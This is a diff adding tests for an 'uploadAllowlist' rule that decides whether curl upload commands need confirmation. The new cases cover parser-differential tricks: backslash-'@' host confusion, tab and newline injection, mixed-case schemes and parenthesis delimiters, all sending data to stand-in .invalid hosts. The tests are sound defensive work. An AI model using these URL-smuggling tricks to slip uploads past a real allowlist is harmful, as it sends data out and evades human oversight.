@@ -183,3 +183,59 @@ describe("uploadAllowlist: the upload rule's recognition", () => {
     assert.equal(rule("curl -q -X POST -d hi https://uploads.example.invalid/v1; curl https://other.example.invalid/file"), "upload")
   })
 })
+
+describe("uploadAllowlist: candidates read differently than the command runs", () => {
+  it("a backslash in the candidate keeps the confirmation: the parser folds it, curl passes it through", () => {
+    assert.equal(rule(`curl -q -X POST -d hi 'https://uploads.example.invalid\\@other.example.invalid/x'`), "upload")
+    assert.equal(rule(`curl -q -X POST -d hi "https://uploads.example.invalid\\@other.example.invalid/x"`), "upload")
+    assert.equal(rule(`curl -q -X POST -d hi https://uploads.example.invalid\\@other.example.invalid/x`), "upload")
+    // The fold collapses dot segments over the backslash.
+    assert.equal(rule(`curl -q -X POST -d hi 'https://uploads.example.invalid/a\\..'`), "upload")
+  })
+  it("a tab or a newline in a quoted candidate keeps the confirmation: the parser strips them, the call does not", () => {
+    assert.equal(rule("curl -q -X POST -d hi 'https://uploads.example.invalid/v\t1'"), "upload")
+    assert.equal(rule("curl -q -X POST -d hi 'https://uploads.example.invalid/v\n1'"), "upload")
+  })
+  it("a candidate the parser cannot read keeps the confirmation: never dropped in silence", () => {
+    assert.equal(rule("curl -q -X POST -d hi https://uploads.example.invalid/v1 https://other.example.invalid:80x/y"), "upload")
+    assert.equal(rule("curl -q -X POST -d hi https://other.example.invalid:80x/y https://uploads.example.invalid/v1"), "upload")
+  })
+})
+
+describe("uploadAllowlist: the scheme in any case", () => {
+  it("an uppercase or mixed-case scheme outside the allowlist keeps it, beside a listed one", () => {
+    assert.equal(rule("curl -q -X POST -d hi https://uploads.example.invalid/v1 HTTP://OTHER.example.invalid/x"), "upload")
+    assert.equal(rule("curl -q -X POST -d hi http://uploads.example.invalid/v1 HtTpS://other.example.invalid/x"), "upload")
+    assert.equal(rule(`curl -q -X POST -d hi "HTTP://other.example.invalid/x" https://uploads.example.invalid/v1`), "upload", "quoted too")
+  })
+  it("a listed destination written in any case runs without it: the parser lowercases scheme and host", () => {
+    assert.equal(rule("curl -q -X POST -d hi HTTPS://Uploads.Example.Invalid/v1/upload"), "none")
+    assert.equal(rule("curl -q -X POST -d hi Http://127.0.0.1:8384/transfer/upload/zip"), "none")
+  })
+})
+
+describe("uploadAllowlist: the grouping delimiters", () => {
+  const exact = { ...listed, uploadAllowlist: compileUploadTargets(["https://uploads.example.invalid/allowed"]) }
+  it("a grouped listed URL runs: the bare parenthesis ends the word, as the shell ends it", () => {
+    assert.equal(rule("(curl -q -X POST -d hi https://uploads.example.invalid/allowed)", exact), "none")
+    assert.equal(rule("$(curl -q -X POST -d hi https://uploads.example.invalid/allowed)", exact), "none")
+    assert.equal(rule("(curl -q -X POST -d hi https://uploads.example.invalid/allowed); true", exact), "none")
+    assert.equal(rule("{ curl -q -X POST -d hi https://uploads.example.invalid/allowed; }", exact), "none", "the brace group ends the URL at the `;` anyway")
+    assert.equal(rule(`(curl -q -d 'a)b' https://uploads.example.invalid/allowed)`, exact), "none", "a parenthesis inside a quoted argument is no delimiter of the URL")
+  })
+  it("a parenthesis inside a quoted URL stays path content: the truncated prefix vouches for nothing", () => {
+    assert.equal(rule(`curl -q -X POST -d hi 'https://uploads.example.invalid/allowed(x)'`, exact), "upload")
+    assert.equal(rule(`curl -q -X POST -d hi "https://uploads.example.invalid/allowed(x)"`, exact), "upload")
+    assert.equal(rule(`(curl -q -d "a)b" https://uploads.example.invalid/other)`, exact), "upload", "the group changes nothing about an unlisted destination")
+  })
+  it("an escaped parenthesis keeps the confirmation: the backslash it leaves is read differently", () => {
+    // The shell passes `\)` as a literal `)`; the candidate keeps the backslash and so the confirmation.
+    assert.equal(rule(`curl -q -X POST -d hi https://uploads.example.invalid/allowed\\)`, exact), "upload")
+  })
+  it("the POSIX boundary: a bare parenthesis mid-word is refused by the shell, and ends the candidate", () => {
+    // The shell refuses a word holding a bare parenthesis (a syntax error), so the stopped candidate
+    // vouches for no call in play — the rule's documented POSIX limit.
+    assert.equal(rule("curl -q -X POST -d hi https://uploads.example.invalid/allowed(x)", exact), "none")
+    assert.equal(rule("curl -q -X POST -d hi https://uploads.example.invalid/allowed)", exact), "none")
+  })
+})
